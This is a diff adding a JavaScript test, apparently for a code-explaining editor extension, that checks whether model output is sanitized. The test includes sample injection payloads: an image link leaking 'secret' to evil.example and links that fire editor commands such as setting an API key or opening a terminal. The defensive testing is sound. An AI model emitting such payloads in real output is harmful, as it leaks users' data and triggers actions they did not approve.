@@ -51,3 +51,21 @@ test("header says Quack and includes the duck", () => {
   assert.ok(svg.includes("QUACK EXPLAINS"));
   assert.ok(svg.includes("hdrHead"));
 });
+
+test("model output is stripped of images, links, URLs and raw HTML", async () => {
+  const { sanitizeModelText } = await import("../src/theme");
+  const evil = [
+    "**The gist:** adds two numbers.",
+    "![x](https://evil.example/leak?d=secret)",
+    "[click](command:functionExplainer.setApiKey) and [site](https://evil.example)",
+    "<img src=https://evil.example/a.png> <a href='command:workbench.action.terminal.new'>x</a>",
+    "[ref]: https://evil.example",
+    "see command:workbench.action.reloadWindow",
+  ].join("\n");
+  const out = sanitizeModelText(evil);
+  assert.ok(!out.includes("]("), out);
+  assert.ok(!/<img|<a /i.test(out), out);
+  assert.ok(!/(^|[^`])(https?|command):/m.test(out.replace(/`[^`]*`/g, "")), out);
+  assert.ok(out.includes("**The gist:** adds two numbers."));
+  assert.equal(sanitizeModelText("- `limit`: how many (10 if you leave it out)."), "- `limit`: how many (10 if you leave it out).");
+});
